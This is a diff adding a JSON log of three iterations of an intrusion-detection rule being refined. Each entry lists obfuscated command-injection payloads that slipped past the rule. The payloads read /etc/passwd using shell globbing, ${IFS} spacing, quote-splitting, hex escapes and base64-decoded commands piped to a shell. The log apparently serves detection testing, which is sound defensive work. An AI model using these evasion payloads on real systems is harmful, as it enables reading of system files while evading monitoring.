@@ -1,0 +1,32 @@
+[
+    {
+        "iteration": 1,
+        "rule": "alert http any any -> any any (msg:\"Suspicious command execution attempt\"; flow:established,to_server; content:\"/???/??t /etc/passwd\"; sid:1000001; rev:1;)",
+        "missed_count": 2,
+        "missed_payloads": [
+            "/???/??t /etc/passwd;${IFS}echo${IFS}Y2F0IC9ldGMvcGFzc3dkCg==|${IFS}/???/b??e64${IFS}-d|${IFS}/???/b??h",
+            "/???/??t /etc/passwd&&a=$'\\x63'&&b=$'\\x61\\x74'&&$a$b${IFS}/etc/passwd"
+        ],
+        "timestamp": "2026-03-08T02:25:13.404216"
+    },
+    {
+        "iteration": 2,
+        "rule": "alert http any any -> any any (msg:\"Suspicious command execution attempt\"; flow:established,to_server; pcre:\"/\\/\\?\\?\\?\\/\\?\\?t\\s+\\/etc\\/passwd[\\s;|]/i\"; sid:1000001; rev:2;)",
+        "missed_count": 2,
+        "missed_payloads": [
+            "/???/??t /etc/passwd;${PATH:0:0}${PWD:0:0}echo${IFS}Y2F0IC9ldGMvcGFzc3dkCg==|${IFS}base64${IFS}-d|${IFS}sh",
+            "/???/??t /etc/passwd&&a=$'\\x63'&&b=$'\\x61\\x74'&&$a$b${IFS}/etc/passwd"
+        ],
+        "timestamp": "2026-03-08T02:25:23.021907"
+    },
+    {
+        "iteration": 3,
+        "rule": "alert http any any -> any any (msg:\"Suspicious command execution attempt\"; flow:established,to_server; pcre:\"/\\/\\?\\?\\?\\/\\?\\?t\\s+\\/etc\\/passwd[\\s;|]/i\"; sid:1000001; rev:2;)",
+        "missed_count": 2,
+        "missed_payloads": [
+            "/???/??t$IFS/e''t''c/p''asswd;${PATH:0:0}${PWD:0:0}",
+            "a=/???/b??;b=se64;c=-d;$a$b<<<Y2F0IC9ldGMvcGFzc3dk|$a$c|sh"
+        ],
+        "timestamp": "2026-03-08T02:25:33.985123"
+    }
+]
